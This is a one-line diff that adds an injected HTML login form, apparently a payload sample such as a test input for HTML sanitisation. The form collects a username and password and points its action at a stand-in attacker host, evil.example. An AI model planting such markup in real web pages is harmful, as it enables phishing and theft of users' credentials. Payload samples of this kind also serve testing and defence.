@@ -1,0 +1,1 @@
+<form method=post action=//evil.example/login><input name=u><input type=password name=p><button formaction=/x></form>
